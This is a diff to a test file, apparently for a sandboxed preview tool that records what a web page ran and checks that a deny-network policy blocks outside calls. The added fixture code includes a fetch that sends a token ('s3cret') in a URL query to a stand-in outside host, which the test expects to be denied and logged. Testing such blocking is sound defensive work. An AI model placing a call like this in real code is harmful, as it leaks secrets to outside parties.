@@ -19,7 +19,27 @@ test("what a preview ran is kept too: what its page ran on this machine and in g
 	await ask("files.write", { "path": "evpreview/src/said.js", "content": "export function said(count) {\n\treturn count > 1 ? \"many\" : \"once\";\n}\n" });
 	await ask("files.write", { "path": "evpreview/one.js", "content": "const first = \"one\";\n" });
 	await ask("files.write", { "path": "evpreview/two.js", "content": "document.title = first + \" two\";\n" });
-	await ask("files.write", { "path": "evpreview/src/main.ts", "content": "import { said } from \"./said.js\";\n\nconst hooks: { onClick?: () => void } = { \"onClick\": () => undefined };\nconst button = document.querySelector(\"button\")!;\nlet count = 0;\n\nbutton.textContent = \"ready\";\nbutton.addEventListener(\"click\", () => {\n\tcount += 1;\n\thooks.onClick?.();\n\tbutton.textContent = said(count);\n});\n" });
+	await ask("files.write", { "path": "evpreview/src/main.ts", "content": "import { said } from \"./said.js\";\n\nvoid fetch(\"https://outside.example/a?token=s3cret\").catch(() => undefined);\n\nconst hooks: { onClick?: () => void } = { \"onClick\": () => undefined };\nconst button = document.querySelector(\"button\")!;\nlet count = 0;\n\nbutton.textContent = \"ready\";\nbutton.addEventListener(\"click\", () => {\n\tcount += 1;\n\thooks.onClick?.();\n\tbutton.textContent = said(count);\n});\n" });
+	// (a call outside, which the policy denies, so it goes nowhere)
+	await ask("files.write", {
+		"path": ".silo/policy.json",
+		"content": JSON.stringify({
+			"version": 1,
+			"rules": [
+				{
+					"when": {
+						"logicalType_id": "all",
+						"predicates": [
+							{ "target_id": "capability", "operator_id": "is", "argument": "net" }
+						]
+					},
+					"then": [
+						{ "action_id": "deny" }
+					]
+				}
+			]
+		})
+	});
 	await session.terminal("cd evpreview && vite", { "fresh": true });
 
 	// (its page, instrumented: its script ran, the handler with it)
@@ -87,6 +107,17 @@ test("what a preview ran is kept too: what its page ran on this machine and in g
 		Object.keys(run?.files ?? {}).includes("evpreview/src/main.ts")
 	], ["preview", 0, true], JSON.stringify(kept));
 
+	// (what its call did, by the policy that denied it, its address without its query)
+	assert.deepEqual(run.effects, [
+		{
+			"capability": "net",
+			"resource": "https://outside.example/a",
+			"how": "denied",
+			"calls": 1,
+			"decided": "policy"
+		}
+	]);
+
 	const [committedFile] = (await ask("files.glob", { "pattern": ".silo/evidence/**/evpreview/src/main.ts.jsonl" })).files;
 	const committed = await linesOf(committedFile);
 
@@ -98,4 +129,5 @@ test("what a preview ran is kept too: what its page ran on this machine and in g
 	assert.deepEqual(plain.map((file) => file.slice(file.indexOf("evpreview/"))), ["evpreview/src/said.js.jsonl"]);
 	assert.ok((await linesOf(plain[0])).some(({ kind, ran }) => kind === "reached" && ran === true), "what the page ran of its plain JavaScript");
 	await ask("files.delete", { "path": "evpreview" });
+	await ask("files.delete", { "path": ".silo/policy.json" });
 });
